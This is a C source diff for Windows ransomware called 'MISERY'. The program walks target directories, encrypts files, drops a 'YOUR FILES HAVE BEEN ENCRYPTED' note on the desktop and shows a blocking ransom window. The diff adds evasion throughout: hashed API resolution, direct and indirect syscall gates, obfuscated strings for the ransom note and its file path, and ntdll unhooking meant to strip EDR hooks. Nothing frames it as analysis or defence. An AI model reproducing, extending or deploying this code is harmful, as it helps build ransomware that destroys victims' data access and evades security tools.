     }
 
+    tMultiByteToWideChar pMB2WC = (tMultiByteToWideChar)(void *)MsResolveK32(
+        H_FN_MULTIBYTETOWIDECHAR);
+    if (!pMB2WC) {
+        MiseryLog(MISERY_LOG_ERROR, "Encryption: Failed to resolve MultiByteToWideChar");
+        return MiseryPhaseTransition(PHASE_ENCRYPTION, false);
+    }
+
     FILEOPS_CONFIG cfg = {0};
     cfg.threadCount   = 8;
     cfg.ioBufferSize  = (64 * 1024);
@@ -647,8 +722,8 @@ static bool ExecutePhaseEncryption(void) {
 
     for (int i = 0; g_target_dirs[i]; i++) {
         WCHAR widePath[FILEOPS_MAX_PATH];
-        MultiByteToWideChar(CP_UTF8, 0, g_target_dirs[i], -1,
-                            widePath, FILEOPS_MAX_PATH);
+        pMB2WC(CP_UTF8, 0, g_target_dirs[i], -1,
+                widePath, FILEOPS_MAX_PATH);
         FileOps_TraverseAndQueue(fctx, widePath);
     }
 
@@ -679,21 +754,25 @@ static bool ExecutePhaseRansomNote(void) {
     MiseryLog(MISERY_LOG_INFO, "Starting RANSOM NOTE phase.");
 
     /* Drop text note on desktop */
-    const char *note_content =
-        "\n"
-        "YOUR FILES HAVE BEEN ENCRYPTED\n"
-        "\n"
-        "\n"
-        "\n";
+    char note_content[48];
+    SeDec(note_content, ms_ransom, sizeof(ms_ransom));
+
+    tSHGetFolderPathA pShGetPath = (tSHGetFolderPathA)(void *)RslrResolve(
+        H_MOD_SHELL32, H_FN_SHGETFOLDERPATHA);
 
     char desktop_path[MAX_PATH];
-    if (SHGetFolderPathA(NULL, CSIDL_DESKTOP, NULL, 0, desktop_path) == S_OK) {
+    if (pShGetPath &&
+        pShGetPath(NULL, CSIDL_DESKTOP, NULL, 0, desktop_path) == S_OK) {
+        char noteFmt[16];
+        SeDec(noteFmt, ms_notefmt, sizeof(ms_notefmt));
         char note_path[MAX_PATH * 2];
-        snprintf(note_path, sizeof(note_path), "%s\\README.txt", desktop_path);
+        snprintf(note_path, sizeof(note_path), noteFmt, desktop_path);
+        SecureZeroMemory(noteFmt, sizeof(noteFmt));
         UtilsDropRansomNote(note_path, note_content);
     }
+    SecureZeroMemory(note_content, sizeof(note_content));
 
-    /* Show GUI window â€“ BLOCKING */
+    /* Show GUI window — BLOCKING */
     ShowRansomNoteWindow();
 
     return MiseryPhaseTransition(PHASE_RANSOM_NOTE, true);
@@ -701,12 +780,12 @@ static bool ExecutePhaseRansomNote(void) {
 
 static bool ExecutePhaseCleanup(void) {
     MiseryLog(MISERY_LOG_INFO, "Starting CLEANUP phase...");
+    SyscCleanup();
+    RslrCleanup();
     CleanupCrypto();
     return MiseryPhaseTransition(PHASE_CLEANUP, true);
 }
 
-
- // this is MAIN
 
 int main(int argc, char **argv) {
     DWORD start_time = GetTickCount();
@@ -718,6 +797,26 @@ int main(int argc, char **argv) {
 
     puts("MISERY");
     MiseryLog(MISERY_LOG_INFO, "Initialization");
+
+    /* Initialize resolver + syscall gate early so both
+       encrypt and decrypt paths can use resolved APIs. */
+    if (!RslrInit())
+        MiseryLog(MISERY_LOG_WARN, "Resolver init failed — API hashing degraded");
+    else
+        MiseryLog(MISERY_LOG_INFO, "Resolver initialized (ntdll=%p kernel32=%p)",
+                  (void *)g_rslr_ntdll, (void *)g_rslr_kernel32);
+
+    if (!SyscInit())
+        MiseryLog(MISERY_LOG_WARN, "Syscall init failed — direct syscalls unavailable");
+    else
+        MiseryLog(MISERY_LOG_INFO, "Syscall gate ready (%s mode)",
+                  SyscIsAvailable(H_FN_NTPROTECTVIRTUALMEMORY) ? "indirect" : "direct");
+
+    if (!InitTargetDirs()) {
+        MiseryLog(MISERY_LOG_ERROR, "No target directories found!");
+        MiseryCleanupContext();
+        return 1;
+    }
 
     bool decryptmode = (argc > 1 && strcmp(argv[1], "-d") == 0);
 
@@ -754,25 +853,12 @@ int main(int argc, char **argv) {
                   keyHex[3],keyHex[4],keyHex[5],keyHex[6],keyHex[7],'.','.','.',0}
                   : "???");
 
-        /* Convert hex to raw bytes */
-        BYTE salt[SALT_SIZE] = {0};
-        if (!hex_to_bytes(saltHex, strlen(saltHex), salt, sizeof(salt))) {
-            MiseryLog(MISERY_LOG_ERROR, "Decrypt: Failed to parse salt hex");
-            return 1;
-        }
-
-        BYTE rawKey[RAW_KEY_SIZE];
-        if (!hex_to_bytes(keyHex, strlen(keyHex), rawKey, sizeof(rawKey))) {
-            MiseryLog(MISERY_LOG_ERROR, "Decrypt: Failed to parse key hex");
-            SecureZeroMemory(rawKey, sizeof(rawKey));
-            return 1;
-        }
-
-        CleanupCrypto();
-        CRYPTO_ERROR cerr = InitCryptoRaw(rawKey, RAW_KEY_SIZE, salt);
-        SecureZeroMemory(rawKey, sizeof(rawKey));
-        if (cerr != CRYPTO_SUCCESS) {
-            MiseryLog(MISERY_LOG_ERROR, "InitCryptoRaw failed: %s", GetErrorString(cerr));
+        size_t saltLen = strlen(saltHex);
+        size_t keyLen  = strlen(keyHex);
+        if (saltLen != SALT_SIZE * 2 || keyLen != (size_t)RAW_KEY_SIZE * 2) {
+            MiseryLog(MISERY_LOG_ERROR,
+                      "Decrypt: Keyfile format invalid (salt=%zu, key=%zu hex chars)",
+                      saltLen, keyLen);
             MiseryCleanupContext();
             return 1;
         }
@@ -783,7 +869,7 @@ int main(int argc, char **argv) {
                       "Decrypt: %lld files decrypted, %lld failed",
                       stats.filesSucceeded, stats.filesFailed);
         } else {
-            MiseryLog(MISERY_LOG_ERROR, "Decrypt: Failed â€“ wrong key or corrupt data");
+            MiseryLog(MISERY_LOG_ERROR, "Decrypt: Failed — wrong key or corrupt data");
         }
 
         CleanupCrypto();
@@ -793,9 +879,13 @@ int main(int argc, char **argv) {
     }
 
 
-     //ENCRYPT MODE
-
     MiseryLog(MISERY_LOG_INFO, "Mode: ENCRYPT");
+
+    /* ntdll unhook — encrypt path only (restores clean .text from disk) */
+    if (!DefenseUnhookNtdll())
+        MiseryLog(MISERY_LOG_WARN, "ntdll unhook failed — EDR hooks may persist");
+    else
+        MiseryLog(MISERY_LOG_INFO, "ntdll unhook complete — .text restored from disk");
 
     /* Generate 32 cryptographically secure random bytes */
     BYTE rawKey[RAW_KEY_SIZE] = {0};
